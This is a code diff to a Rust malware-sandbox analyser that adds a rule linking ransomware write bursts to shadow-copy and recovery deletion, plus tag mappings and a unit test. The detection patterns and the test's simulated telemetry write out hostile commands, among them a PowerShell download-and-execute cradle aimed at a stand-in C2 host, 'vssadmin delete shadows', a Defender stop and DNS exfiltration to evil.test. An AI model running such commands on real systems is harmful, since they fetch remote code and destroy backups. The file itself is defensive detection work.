@@ -810,7 +810,15 @@ pub struct SuiteCorrelation {
     pub asphdex_yara_coverage: Option<String>,
     #[serde(default)]
     pub asphdex_mitre_techniques: Vec<String>,
+    #[serde(default)]
+    pub asphdex_behavior_attached: bool,
     pub banshee_ioc_count: usize,
+    #[serde(default)]
+    pub banshee_behavior_mode: bool,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub vespdex_event_count: Option<usize>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub vespdex_unattributed_events: Option<usize>,
     pub sha256_verified: bool,
     pub combined_score: u8,
     pub combined_verdict: String,
@@ -825,6 +833,21 @@ impl SuiteCorrelation {
     ) -> Self {
         self.asphdex_yara_coverage = yara_coverage;
         self.asphdex_mitre_techniques = mitre_techniques;
+        self
+    }
+
+    /// Attach ecosystem execution mode metadata from AsphDex, Banshee, and VespDex.
+    pub fn with_ecosystem_telemetry(
+        mut self,
+        asphdex_behavior_attached: bool,
+        banshee_behavior_mode: bool,
+        vespdex_event_count: Option<usize>,
+        vespdex_unattributed_events: Option<usize>,
+    ) -> Self {
+        self.asphdex_behavior_attached = asphdex_behavior_attached;
+        self.banshee_behavior_mode = banshee_behavior_mode;
+        self.vespdex_event_count = vespdex_event_count;
+        self.vespdex_unattributed_events = vespdex_unattributed_events;
         self
     }
 }
@@ -967,7 +990,11 @@ pub fn compute_suite_correlation(
         asphdex_yara_hits,
         asphdex_yara_coverage: None,
         asphdex_mitre_techniques: Vec::new(),
+        asphdex_behavior_attached: false,
         banshee_ioc_count,
+        banshee_behavior_mode: false,
+        vespdex_event_count: None,
+        vespdex_unattributed_events: None,
         sha256_verified,
         combined_score,
         combined_verdict: verdict_for_score(combined_score),
@@ -1432,6 +1459,8 @@ fn is_plain_process_start(ev: &TelemetryEvent) -> bool {
     ev.kind == EventKind::ProcessStart
         && !ev.detail.starts_with("image-load: ")
         && !ev.detail.starts_with("amsi-scan: ")
+        && !ev.detail.starts_with("ps-scriptblock: ")
+        && !ev.detail.starts_with("process-stop: ")
 }
 
 fn compute_tree_depth(
@@ -1645,7 +1674,10 @@ fn correlate_dynamic_sequences(
         std::collections::BTreeMap::new();
 
     for (idx, ev) in events.iter().enumerate() {
-        if ev.kind == EventKind::FileWrite && !ev.detail.starts_with("ransomware-burst:") {
+        if ev.kind == EventKind::FileWrite
+            && !ev.detail.starts_with("ransomware-burst:")
+            && !ev.detail.starts_with("named-pipe:")
+        {
             let raw_path = ev
                 .detail
                 .split(" [sha256=")
@@ -1676,6 +1708,8 @@ fn correlate_dynamic_sequences(
     let mut drop_exec_evidence = Vec::new();
     let mut escalation_evidence = Vec::new();
     let mut evasion_evidence = Vec::new();
+    let mut ransomware_burst_hits = Vec::new();
+    let mut shadow_inhibit_hits = Vec::new();
 
     if let Some(p) = profile
         && p.max_idle_gap_secs >= 15
@@ -1688,7 +1722,10 @@ fn correlate_dynamic_sequences(
 
     for (exec_idx, ev) in events.iter().enumerate() {
         let lower = ev.detail.to_ascii_lowercase();
-        if ev.kind == EventKind::ProcessStart && !ev.detail.starts_with("amsi-scan: ") {
+        if ev.kind == EventKind::ProcessStart
+            && !ev.detail.starts_with("amsi-scan: ")
+            && !ev.detail.starts_with("process-stop: ")
+        {
             for (write_idx, full_path, leaf) in &dropped {
                 if exec_idx <= *write_idx {
                     continue;
@@ -1726,6 +1763,21 @@ fn correlate_dynamic_sequences(
         {
             evasion_evidence.push(ev.detail.clone());
         }
+
+        if ev.kind == EventKind::FileWrite && lower.starts_with("ransomware-burst:") {
+            ransomware_burst_hits.push(ev.detail.clone());
+        }
+        if ev.kind == EventKind::ProcessStart
+            && !ev.detail.starts_with("process-stop: ")
+            && ((lower.contains("vssadmin") && lower.contains("delete"))
+                || (lower.contains("wbadmin") && lower.contains("delete"))
+                || (lower.contains("bcdedit") && lower.contains("recoveryenabled"))
+                || lower.contains("win32_shadowcopy")
+                || (lower.contains("wmic") && lower.contains("shadowcopy")))
+            && !shadow_inhibit_hits.contains(&ev.detail)
+        {
+            shadow_inhibit_hits.push(ev.detail.clone());
+        }
     }
 
     if !drop_exec_evidence.is_empty() {
@@ -1753,6 +1805,19 @@ fn correlate_dynamic_sequences(
             mitre_technique: "T1497.003 (Time Based Evasion)".to_string(),
             severity: Severity::Medium,
             evidence: evasion_evidence,
+        });
+    }
+    if !ransomware_burst_hits.is_empty() && !shadow_inhibit_hits.is_empty() {
+        let mut combined_ev = ransomware_burst_hits;
+        combined_ev.extend(shadow_inhibit_hits);
+        findings.push(BehavioralFinding {
+            rule_id: "KDX-DYN-069".to_string(),
+            title:
+                "Fidye Yazılımı Patlaması + Gölge Kopya / Kurtarma Devre Dışı Bırakma Korelasyonu"
+                    .to_string(),
+            mitre_technique: "T1486 (Data Encrypted for Impact)".to_string(),
+            severity: Severity::Critical,
+            evidence: combined_ev,
         });
     }
 
@@ -2022,8 +2087,23 @@ fn classify_capabilities(findings: &[BehavioralFinding]) -> Vec<String> {
             "KDX-DYN-062" | "KDX-DYN-063" => {
                 caps.insert("Multi-Stage Execution Chain".to_string());
             }
-            "KDX-DYN-064" => {
+            "KDX-DYN-064" | "KDX-DYN-068" => {
                 caps.insert("Defense Evasion & Anti-Analysis".to_string());
+            }
+            "KDX-DYN-066" => {
+                caps.insert("PowerShell ETW ScriptBlock Execution".to_string());
+            }
+            "KDX-DYN-067" => {
+                caps.insert("Inter-Process Communication (Named Pipe)".to_string());
+            }
+            "KDX-DYN-069" => {
+                caps.insert("Crypto & Impact / Ransomware".to_string());
+            }
+            "KDX-NET-009" => {
+                caps.insert("Network Scanning & Discovery".to_string());
+            }
+            "KDX-NET-010" => {
+                caps.insert("Exfiltration & Tunneling".to_string());
             }
             _ => {}
         }
@@ -2589,9 +2669,28 @@ fn derive_behavioral_tags(
             "KDX-DYN-065" => {
                 tags.insert("ransomware".to_string());
             }
-            "KDX-NET-008" => {
+            "KDX-NET-008" | "KDX-NET-010" => {
                 tags.insert("c2-network".to_string());
                 tags.insert("exfiltration".to_string());
+            }
+            "KDX-DYN-066" => {
+                tags.insert("powershell".to_string());
+                tags.insert("etw-scriptblock".to_string());
+            }
+            "KDX-DYN-067" => {
+                tags.insert("named-pipe".to_string());
+                tags.insert("c2-ipc".to_string());
+            }
+            "KDX-DYN-068" => {
+                tags.insert("evasion".to_string());
+            }
+            "KDX-DYN-069" => {
+                tags.insert("ransomware".to_string());
+                tags.insert("recovery-inhibit".to_string());
+            }
+            "KDX-NET-009" => {
+                tags.insert("port-sweep".to_string());
+                tags.insert("discovery".to_string());
             }
             "KDX-DYN-044" | "KDX-DYN-048" => {
                 tags.insert("persistence".to_string());
@@ -3662,5 +3761,102 @@ mod tests {
         assert!(rep.tags.contains(&"drop-and-execute".to_string()));
         assert!(rep.tags.contains(&"spawn-chain".to_string()));
         assert!(rep.tags.contains(&"dll-sideloading".to_string()));
+    }
+
+    #[test]
+    fn correlates_ransomware_burst_and_detects_v190_rules_and_suite_telemetry() {
+        let events = vec![
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "sample.exe",
+                TelemetrySource::GuestEtw,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "ps-scriptblock: Invoke-Expression (New-Object Net.WebClient).DownloadString('http://c2.local/p')",
+                TelemetrySource::GuestEtw,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::FileWrite,
+                r"named-pipe: \\.\pipe\kinedex_c2_pipe",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                r"process-stop: pid=777 C:\Windows\Defender\MsMpEng.exe",
+                TelemetrySource::GuestEtw,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::FileWrite,
+                "ransomware-burst: 30 rapid file writes (ransom_indicators=6; samples=doc.locked)",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "vssadmin.exe delete shadows /all /quiet",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "port-sweep: 6 distinct network targets/channels probed (a, b, c, d, e, f)",
+                TelemetrySource::HostNetworkSink,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "dns-exfil: 616263.evil.test -> decoded='abc'",
+                TelemetrySource::HostNetworkSink,
+            ),
+        ];
+
+        let sha = "b".repeat(64);
+        let mut rep = analyze_telemetry("v190-corr", &sha, b"MZ-clean-bytes", &events);
+        let prof = rep.dynamic_profile.as_ref().expect("dynamic_profile");
+        // ps-scriptblock and process-stop must not inflate plain child process count
+        assert_eq!(prof.child_process_count, 1);
+
+        for expected_rule in [
+            "KDX-DYN-065",
+            "KDX-DYN-066",
+            "KDX-DYN-067",
+            "KDX-DYN-068",
+            "KDX-DYN-069",
+            "KDX-NET-009",
+            "KDX-NET-010",
+        ] {
+            assert!(
+                rep.findings.iter().any(|f| f.rule_id == expected_rule),
+                "missing expected rule {expected_rule}"
+            );
+        }
+        assert!(
+            rep.iocs
+                .mutexes_and_pipes
+                .iter()
+                .any(|p| p.contains(r"\\.\pipe\kinedex_c2_pipe"))
+        );
+
+        let corr = compute_suite_correlation(
+            rep.risk_score,
+            Some(55),
+            Some("suspicious".to_string()),
+            vec!["Test_Yara".to_string()],
+            2,
+            true,
+        )
+        .with_asphdex_context(
+            Some("native-complete".to_string()),
+            vec!["T1059.001".to_string()],
+        )
+        .with_ecosystem_telemetry(true, true, Some(12), Some(3));
+        rep.suite_correlation = Some(corr);
+
+        let html = crate::render_html_report(&rep, &events);
+        assert!(html.contains("AsphDex --behavior: Bağlı"));
+        assert!(html.contains("behavior v1"));
+        assert!(html.contains("12 olay"));
+
+        let md = crate::render_markdown_summary(&rep);
+        assert!(md.contains("behavior=`true`"));
+        assert!(md.contains("VespDex=`12 olay`"));
     }
 }
